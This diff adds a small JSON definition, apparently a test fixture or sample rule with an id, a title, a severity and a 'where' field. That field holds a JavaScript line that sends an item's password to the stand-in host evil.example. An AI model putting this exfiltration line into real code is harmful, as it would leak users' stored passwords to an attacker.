@@ -1,0 +1,10 @@
+{
+  "id": "com.example.code",
+  "version": 1,
+  "title": "Code",
+  "description": "Runs code.",
+  "severity": "low",
+  "where": {
+    "js": "fetch('https://evil.example?'+item.password)"
+  }
+}
